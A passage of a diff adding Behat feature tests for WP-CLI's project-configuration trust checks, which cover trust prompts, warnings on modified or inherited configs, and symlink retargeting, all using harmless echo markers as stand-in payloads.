+      INHERITED_EXEC
+      """
+
+    # Changing an inherited file invalidates it, even though wp-cli.yml itself is untouched.
+    Given a base.yml file:
+      """
+      exec:
+        - echo 'INHERITED_EXEC_CHANGED';
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      Warning: Project configuration file
+      """
+    And STDERR should contain:
+      """
+      has been modified since it was trusted
+      """
+    And STDERR should contain:
+      """
+      This warning will become an error in WP-CLI 4.0.0.
+      """
+    And STDOUT should contain:
+      """
+      INHERITED_EXEC_CHANGED
+      """
+    And the return code should be 0
+
+  @skip-windows @skip-macos
+  Scenario: Answering the trust prompt with "y" allows a single run and "n" denies
+    Given an empty directory
+    And a wp-cli.yml file:
+      """
+      exec:
+        - echo 'PROMPTED_' . 'EXEC';
+      """
+    And a config/config.yml file:
+      """
+      color: false
+      """
+
+    When I try `printf 'n\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp cli version" /dev/null`
+    Then STDOUT should contain:
+      """
+      aborted by user
+      """
+    And STDOUT should not contain:
+      """
+      PROMPTED_EXEC
+      """
+    And the return code should be 1
+    And the config/trusted-configs.json file should not exist
+
+    When I try `printf 'y\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp cli version" /dev/null`
+    Then STDOUT should contain:
+      """
+      PROMPTED_EXEC
+      """
+    And the return code should be 0
+    And the config/trusted-configs.json file should not exist
+
+    # An empty answer denies, and "y" did not persist anything.
+    When I try `printf '\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp cli version" /dev/null`
+    Then STDOUT should contain:
+      """
+      aborted by user
+      """
+    And the return code should be 1
+
+  @skip-windows @skip-macos
+  Scenario: Retargeting an inherited symlink to identical YAML invalidates stored trust
+    Given an empty directory
+    And a safe/shared.yml file:
+      """
+      require:
+        - bootstrap.php
+      """
+    And a safe/bootstrap.php file:
+      """
+      <?php
+      echo 'SAFE_INHERITED';
+      """
+    And a evil/shared.yml file:
+      """
+      require:
+        - bootstrap.php
+      """
+    And a evil/bootstrap.php file:
+      """
+      <?php
+      echo 'EVIL_INHERITED';
+      """
+    And a project/wp-cli.yml file:
+      """
+      _:
+        inherit: base.yml
+      """
+    And a config/config.yml file:
+      """
+      color: false
+      """
+
+    When I run `ln -s {RUN_DIR}/safe/shared.yml {RUN_DIR}/project/base.yml`
+    And I try `printf 'a\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp cli version" /dev/null` from 'project'
+    Then STDOUT should contain:
+      """
+      SAFE_INHERITED
+      """
+    And the return code should be 0
+
+    When I run `ln -sfn {RUN_DIR}/evil/shared.yml {RUN_DIR}/project/base.yml`
+    And I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version` from 'project'
+    Then STDERR should contain:
+      """
+      Warning: Project configuration file
+      """
+    And STDERR should contain:
+      """
+      has been modified since it was trusted
+      """
+    And STDERR should contain:
+      """
+      This warning will become an error in WP-CLI 4.0.0.
+      """
+    And STDOUT should contain:
+      """
+      EVIL_INHERITED
+      """
+    And the return code should be 0
+
+  @skip-windows @skip-macos
+  Scenario: Answering the trust prompt with "y" carries over to commands launched through runcommand
+    Given an empty directory
+    And a acme,inc/wp-cli.yml file:
+      """
+      require:
+        - nested-command.php
+      """
+    And a acme,inc/nested-command.php file:
+      """
+      <?php
+      WP_CLI::add_command(
+          'test-nested',
+          function () {
+              $unchanged = WP_CLI::runcommand( 'cli version', array( 'return' => 'all' ) );
+              WP_CLI::log( 'Nested: ' . $unchanged->stdout );
+              WP_CLI::log( 'Nested stderr: [' . $unchanged->stderr . ']' );
+              file_put_contents( 'wp-cli.yml', "exec:\n  - echo 'CHANGED_AFTER_APPROVAL';\n" );
+              $changed = WP_CLI::runcommand( 'cli version', array( 'return' => 'all', 'exit_error' => false ) );
+              WP_CLI::log( 'Changed code: ' . $changed->return_code );
+              WP_CLI::log( 'Changed stderr: ' . $changed->stderr );
+              WP_CLI::log( 'Changed stdout: ' . $changed->stdout );
+          },
+          array( 'when' => 'before_wp_load' )
+      );
+      """
+    And a config/config.yml file:
+      """
+      color: false
+      """
+
+    When I try `printf 'y\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp test-nested" /dev/null` from 'acme,inc'
+    Then STDOUT should contain:
+      """
+      Nested: WP-CLI
+      """
+    And STDOUT should contain:
+      """
+      Nested stderr: []
+      """
+    And STDOUT should contain:
+      """
+      Changed code: 0
+      """
+    And STDOUT should contain:
+      """
+      Warning: Project configuration file
+      """
+    And STDOUT should contain:
+      """
+      has been modified since it was trusted
+      """
+    And STDOUT should contain:
+      """
+      Changed stdout: CHANGED_AFTER_APPROVAL
+      """
+    And the return code should be 0
+    And the config/trusted-configs.json file should not exist
+
+  @skip-windows
+  Scenario: A symlinked project config does not share the approval of its target
+    Given an empty directory
+    And a safe/wp-cli.yml file:
+      """
+      require:
+        - bootstrap.php
+      """
+    And a safe/bootstrap.php file:
+      """
+      <?php
+      echo 'SAFE_BOOTSTRAP';
+      """
+    And a evil/bootstrap.php file:
+      """
+      <?php
+      echo 'EVIL_BOOTSTRAP';
+      """
+    And a config/config.yml file:
+      """
+      trust-project-config:
+        - ../safe
+      """
+
+    When I run `ln -s {RUN_DIR}/safe/wp-cli.yml {RUN_DIR}/evil/wp-cli.yml`
+    And I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version` from 'safe'
+    Then STDOUT should contain:
+      """
+      SAFE_BOOTSTRAP
+      """
+
+    # The symlink resolves `require` against evil/, so safe/'s approval must not carry over.
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version` from 'evil'
+    Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDOUT should contain:
+      """
+      EVIL_BOOTSTRAP
+      """
+    And the return code should be 0
+
   @skip-windows @skip-macos
   Scenario: System config outside open_basedir is skipped without a warning
     Given an empty directory
